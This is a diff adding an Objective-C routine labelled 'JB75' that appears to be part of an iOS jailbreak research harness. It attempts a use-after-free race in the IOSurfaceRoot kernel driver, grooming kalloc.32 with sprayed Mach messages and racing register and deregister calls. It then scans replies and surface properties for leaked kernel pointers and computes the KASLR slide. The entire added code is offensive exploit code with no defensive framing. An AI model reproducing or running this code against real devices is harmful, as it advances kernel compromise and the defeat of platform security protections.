@@ -49112,3 +49112,361 @@ void iosurface_orphan_reclaim_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
         done(results);
     });
 }
+
+#pragma mark - JB75: Concurrent UAF Race
+
+void iosurface_concurrent_uaf_race(ISRLogBlock log, ISRDoneBlock done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_HIGH, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        log(@"JB75: === Concurrent UAF Race: Dispatch Deregister+Spray ===");
+        log(@"JB75: Strategy: minimize window between free and groom via concurrent dispatch");
+
+        typedef void*(*ioscrfn)(void*);
+        typedef uint32_t(*iosgidfn)(void*);
+        typedef void(*iossetvalfn)(void*, void*, void*);
+        typedef void*(*ioscopyvalfn)(void*, void*);
+        typedef void*(*ioscopyallvalfn)(void*);
+        typedef void(*cfrel_fn)(void*);
+        typedef int(*callfn)(unsigned int, uint32_t, const uint64_t*, uint32_t, const void*, size_t, uint64_t*, uint32_t*, void*, size_t*);
+        typedef int(*asyncfn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint32_t, const uint64_t*, uint32_t, const void*, size_t, void*, uint32_t*, uint64_t*, uint32_t*);
+        typedef int(*openfn)(unsigned int, unsigned int, uint32_t, unsigned int*);
+        typedef int(*closefn)(unsigned int);
+        typedef void*(*matchfn)(const char*);
+        typedef unsigned int(*getfn)(unsigned int, void*);
+
+        void *iosfh = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
+        if (!iosfh) { results[@"verdict"] = @"NO_FRAMEWORK"; done(results); return; }
+
+        ioscrfn sym_create = (ioscrfn)dlsym(iosfh, "IOSurfaceCreate");
+        iosgidfn sym_getid = (iosgidfn)dlsym(iosfh, "IOSurfaceGetID");
+        iossetvalfn sym_setval = (iossetvalfn)dlsym(iosfh, "IOSurfaceSetValue");
+        ioscopyvalfn sym_copyval = (ioscopyvalfn)dlsym(iosfh, "IOSurfaceCopyValue");
+        ioscopyallvalfn sym_copyall = (ioscopyallvalfn)dlsym(iosfh, "IOSurfaceCopyAllValues");
+        cfrel_fn sym_cfr = (cfrel_fn)dlsym(RTLD_DEFAULT, "CFRelease");
+        callfn sym_call = (callfn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+        asyncfn sym_async = (asyncfn)dlsym(RTLD_DEFAULT, "IOConnectCallAsyncMethod");
+        matchfn sym_match = (matchfn)dlsym(RTLD_DEFAULT, "IOServiceMatching");
+        getfn sym_get = (getfn)dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+        openfn sym_open = (openfn)dlsym(RTLD_DEFAULT, "IOServiceOpen");
+        closefn sym_sc = (closefn)dlsym(RTLD_DEFAULT, "IOServiceClose");
+
+        if (!sym_create || !sym_call || !sym_async || !sym_match || !sym_get || !sym_open) {
+            log(@"JB75: FAIL — missing symbols");
+            results[@"verdict"] = @"DLSYM_FAIL";
+            done(results);
+            return;
+        }
+
+        NSDictionary *sp = @{@"IOSurfaceAllocSize": @(16384)};
+        void *surfRef = sym_create((__bridge void *)sp);
+        uint32_t surfID = surfRef && sym_getid ? sym_getid(surfRef) : 0;
+        log([NSString stringWithFormat:@"JB75: MM0 surfRef=%p surfID=%u", surfRef, surfID]);
+
+        if (!surfRef || !surfID) {
+            results[@"verdict"] = @"NO_SURFACE";
+            done(results);
+            return;
+        }
+
+        void *md0 = sym_match("IOSurfaceRoot");
+        unsigned int svc = sym_get(0, md0);
+        unsigned int conn = 0;
+        sym_open(svc, mach_task_self(), 0, &conn);
+        log([NSString stringWithFormat:@"JB75: MM0 conn=%u svc=%u", conn, svc]);
+
+        if (!conn) {
+            results[@"verdict"] = @"NO_CONNECTION";
+            if (sym_cfr) sym_cfr(surfRef);
+            done(results);
+            return;
+        }
+
+        unsigned int wp = 0;
+        mach_port_allocate(mach_task_self(), 1, &wp);
+
+        int total_kptrs = 0;
+        uint64_t best_leaked = 0;
+
+        // MM1: Mach message groom — spray 32-byte messages to fill kalloc.32
+        log(@"JB75: --- MM1: Mach message groom prep ---");
+        unsigned int spray_ports[8];
+        int spray_port_count = 0;
+        for (int p = 0; p < 8; p++) {
+            unsigned int sp2 = 0;
+            if (mach_port_allocate(mach_task_self(), 1, &sp2) == 0) {
+                mach_port_insert_right(mach_task_self(), sp2, sp2, MACH_MSG_TYPE_MAKE_SEND);
+                spray_ports[spray_port_count++] = sp2;
+            }
+        }
+        log([NSString stringWithFormat:@"JB75: MM1 spray_ports=%d allocated", spray_port_count]);
+
+        // MM2: Concurrent race — 10 rounds
+        log(@"JB75: --- MM2: Concurrent deregister+spray race (10 rounds) ---");
+
+        for (int round = 0; round < 10 && !isr_stopped(); round++) {
+            uint64_t regIn[3] = {surfID, 0xCC75000000000000ULL | (uint64_t)round, 0};
+            int rReg = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+
+            if (rReg != 0) {
+                log([NSString stringWithFormat:@"JB75: MM2 r=%d reg failed 0x%x", round, (unsigned)rReg]);
+                continue;
+            }
+
+            __block volatile int deregDone = 0;
+            dispatch_semaphore_t startGun = dispatch_semaphore_create(0);
+            dispatch_queue_t raceQ = dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_HIGH, 0);
+
+            dispatch_async(raceQ, ^{
+                dispatch_semaphore_wait(startGun, DISPATCH_TIME_FOREVER);
+                jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
+                atomic_store((volatile _Atomic int *)&deregDone, 1);
+            });
+
+            dispatch_async(raceQ, ^{
+                dispatch_semaphore_wait(startGun, DISPATCH_TIME_FOREVER);
+                for (int s = 0; s < spray_port_count && s < 8; s++) {
+                    for (int m = 0; m < 8; m++) {
+                        struct {
+                            mach_msg_header_t hdr;
+                            uint8_t pad[24];
+                        } msg;
+                        memset(&msg, 0, sizeof(msg));
+                        msg.hdr.msgh_bits = MACH_MSGH_BITS_SET(MACH_MSG_TYPE_COPY_SEND, 0, 0, 0);
+                        msg.hdr.msgh_size = sizeof(msg);
+                        msg.hdr.msgh_remote_port = spray_ports[s];
+                        msg.hdr.msgh_local_port = MACH_PORT_NULL;
+                        msg.hdr.msgh_id = 0x75000000 | (round << 16) | (s << 8) | m;
+                        msg.pad[0] = 0xCC;
+                        msg.pad[1] = 0x75;
+                        msg.pad[2] = (uint8_t)round;
+                        msg.pad[3] = (uint8_t)s;
+                        mach_msg(&msg.hdr, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+                                 sizeof(msg), 0, MACH_PORT_NULL, 10, MACH_PORT_NULL);
+                    }
+                }
+            });
+
+            dispatch_semaphore_signal(startGun);
+            dispatch_semaphore_signal(startGun);
+
+            for (int w = 0; w < 1000 && !atomic_load((volatile _Atomic int *)&deregDone); w++) {
+                usleep(10);
+            }
+            usleep(100);
+
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 128; i++) {
+                    NSString *key = [NSString stringWithFormat:@"r%d_%03d", round, i];
+                    uint8_t val[24];
+                    memset(val, 0, 24);
+                    val[0] = 0xCC; val[1] = 0x75; val[2] = (uint8_t)round; val[3] = (uint8_t)i;
+                    for (int j = 4; j < 24; j++) val[j] = (uint8_t)((round * 41 + i + j) & 0xFF);
+                    NSData *data = [NSData dataWithBytes:val length:24];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+            }
+
+            uint64_t regIn2[3] = {surfID, 0xDD75000000000000ULL | (uint64_t)round, 0};
+            int rStale = jb41_callSel(conn, 17, regIn2, 24, 1, wp, sym_call, sym_async);
+
+            int round_msgs = 0;
+            for (int recv = 0; recv < 4; recv++) {
+                uint8_t msgBuf[256];
+                memset(msgBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)msgBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = wp;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, wp, 5, MACH_PORT_NULL);
+                if (kr == 0) {
+                    round_msgs++;
+                    for (int off = 0; off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, msgBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB75: !! KPTR round=%d msgoff=%d val=0x%llx", round, off, qw]);
+                        }
+                    }
+                    log([NSString stringWithFormat:@"JB75: MM2 r=%d GOT MSG id=0x%x size=%u",
+                         round, rh->msgh_id, rh->msgh_size]);
+                }
+            }
+
+            int round_kptrs = 0;
+            if (sym_copyall && surfRef) {
+                void *allVals = sym_copyall(surfRef);
+                if (allVals) {
+                    NSDictionary *dict = (__bridge NSDictionary *)allVals;
+                    for (NSString *key in dict) {
+                        if (![key hasPrefix:[NSString stringWithFormat:@"r%d_", round]]) continue;
+                        id val = dict[key];
+                        if ([val isKindOfClass:[NSData class]]) {
+                            NSData *d = (NSData *)val;
+                            const uint8_t *bytes = (const uint8_t *)[d bytes];
+                            NSUInteger len = [d length];
+                            int differs = 0;
+                            if (len >= 2 && (bytes[0] != 0xCC || bytes[1] != 0x75)) differs = 1;
+                            if (differs) {
+                                log([NSString stringWithFormat:@"JB75: MM2 r=%d STALE key=%@ b0=0x%02x%02x len=%lu",
+                                     round, key, bytes[0], bytes[1], (unsigned long)len]);
+                            }
+                            for (NSUInteger off = 0; off + 8 <= len; off += 8) {
+                                uint64_t qw = 0;
+                                memcpy(&qw, bytes + off, 8);
+                                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                    round_kptrs++;
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = qw;
+                                    log([NSString stringWithFormat:@"JB75: !! PROP_KPTR r=%d key=%@ off=%lu val=0x%llx",
+                                         round, key, (unsigned long)off, qw]);
+                                }
+                            }
+                        }
+                    }
+                    sym_cfr(allVals);
+                }
+            }
+
+            jb41_callSel(conn, 18, regIn2, 24, 0, wp, sym_call, sym_async);
+
+            log([NSString stringWithFormat:@"JB75: MM2 r=%d reg=0x%x stale=0x%x msgs=%d kptrs=%d",
+                 round, (unsigned)rReg, (unsigned)rStale, round_msgs, round_kptrs]);
+        }
+
+        // MM3: Cross-connection UAF race
+        log(@"JB75: --- MM3: Cross-connection UAF race ---");
+        for (int xr = 0; xr < 5 && !isr_stopped(); xr++) {
+            void *md1 = sym_match("IOSurfaceRoot");
+            unsigned int xconn = 0;
+            unsigned int xsvc = sym_get(0, md1);
+            int xokr = sym_open(xsvc, mach_task_self(), 0, &xconn);
+            if (xokr != 0 || !xconn) {
+                log([NSString stringWithFormat:@"JB75: MM3 xr=%d open failed 0x%x", xr, (unsigned)xokr]);
+                continue;
+            }
+
+            uint64_t xreg[3] = {surfID, 0xEE75000000000000ULL | (uint64_t)xr, 0};
+            int xReg = jb41_callSel(conn, 17, xreg, 24, 1, wp, sym_call, sym_async);
+            int xDereg = jb41_callSel(xconn, 18, xreg, 24, 0, wp, sym_call, sym_async);
+
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 64; i++) {
+                    NSString *key = [NSString stringWithFormat:@"x%d_%02d", xr, i];
+                    uint8_t val[24];
+                    memset(val, 0, 24);
+                    val[0] = 0xEE; val[1] = 0x75; val[2] = (uint8_t)xr; val[3] = (uint8_t)i;
+                    NSData *data = [NSData dataWithBytes:val length:24];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+            }
+
+            uint64_t xreg2[3] = {surfID, 0xFF75000000000000ULL | (uint64_t)xr, 0};
+            int xStale = jb41_callSel(conn, 17, xreg2, 24, 1, wp, sym_call, sym_async);
+
+            int xmsgs = 0;
+            for (int recv = 0; recv < 2; recv++) {
+                uint8_t msgBuf[256];
+                memset(msgBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)msgBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = wp;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, wp, 5, MACH_PORT_NULL);
+                if (kr == 0) {
+                    xmsgs++;
+                    for (int off = 0; off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, msgBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB75: !! XCROSS_KPTR xr=%d off=%d val=0x%llx", xr, off, qw]);
+                        }
+                    }
+                }
+            }
+
+            jb41_callSel(conn, 18, xreg2, 24, 0, wp, sym_call, sym_async);
+            sym_sc(xconn);
+
+            log([NSString stringWithFormat:@"JB75: MM3 xr=%d reg=0x%x xdereg=0x%x stale=0x%x msgs=%d",
+                 xr, (unsigned)xReg, (unsigned)xDereg, (unsigned)xStale, xmsgs]);
+        }
+
+        // MM4: Rapid burst register/deregister/re-register (no spray)
+        log(@"JB75: --- MM4: Rapid burst register/deregister/re-register (no spray) ---");
+        int mm4_kptrs = 0;
+        for (int b = 0; b < 20 && !isr_stopped(); b++) {
+            uint64_t bIn[3] = {surfID, 0xAA75000000000000ULL | (uint64_t)b, 0};
+            jb41_callSel(conn, 17, bIn, 24, 1, wp, sym_call, sym_async);
+            jb41_callSel(conn, 18, bIn, 24, 0, wp, sym_call, sym_async);
+            uint64_t bIn2[3] = {surfID, 0xBB75000000000000ULL | (uint64_t)b, 0};
+            int bStale = jb41_callSel(conn, 17, bIn2, 24, 1, wp, sym_call, sym_async);
+
+            uint64_t selOut[16];
+            uint32_t selOutCnt = 16;
+            uint8_t selStruct[256];
+            size_t selStructSz = 256;
+            memset(selOut, 0, sizeof(selOut));
+            memset(selStruct, 0, 256);
+            uint64_t selIn[3] = {surfID, 0, 0};
+            int s9kr = sym_call(conn, 9, selIn, 1, NULL, 0, selOut, &selOutCnt, selStruct, &selStructSz);
+
+            int s9_kptr = 0;
+            for (int o = 0; o < 16; o++) {
+                if ((selOut[o] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                    s9_kptr++;
+                    total_kptrs++;
+                    if (!best_leaked) best_leaked = selOut[o];
+                    log([NSString stringWithFormat:@"JB75: !! MM4_KPTR b=%d sel9_out[%d]=0x%llx", b, o, selOut[o]]);
+                }
+            }
+            for (size_t off = 0; off + 8 <= selStructSz; off += 8) {
+                uint64_t qw = 0;
+                memcpy(&qw, selStruct + off, 8);
+                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                    s9_kptr++;
+                    total_kptrs++;
+                    if (!best_leaked) best_leaked = qw;
+                    log([NSString stringWithFormat:@"JB75: !! MM4_STRUCT_KPTR b=%d off=%zu val=0x%llx", b, off, qw]);
+                }
+            }
+            mm4_kptrs += s9_kptr;
+
+            jb41_callSel(conn, 18, bIn2, 24, 0, wp, sym_call, sym_async);
+
+            if (b % 5 == 0) {
+                log([NSString stringWithFormat:@"JB75: MM4 b=%d stale=0x%x s9=0x%x kptrs=%d",
+                     b, (unsigned)bStale, (unsigned)s9kr, s9_kptr]);
+            }
+        }
+        log([NSString stringWithFormat:@"JB75: MM4 total burst kptrs=%d", mm4_kptrs]);
+
+        for (int p = 0; p < spray_port_count; p++) {
+            mach_port_mod_refs(mach_task_self(), spray_ports[p], MACH_PORT_RIGHT_RECEIVE, -1);
+        }
+        jb41_dropPort(wp);
+        sym_sc(conn);
+
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best_leaked) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best_leaked & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KPTR_%d_best_0x%llx_slide_0x%llx", total_kptrs, best_leaked, slide];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_LEAK_mm2_%d_mm3_%d_mm4_%d", 10, 5, mm4_kptrs];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB75: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB75-race-checkpoint.json", results);
+        if (surfRef && sym_cfr) sym_cfr(surfRef);
+        done(results);
+    });
+}
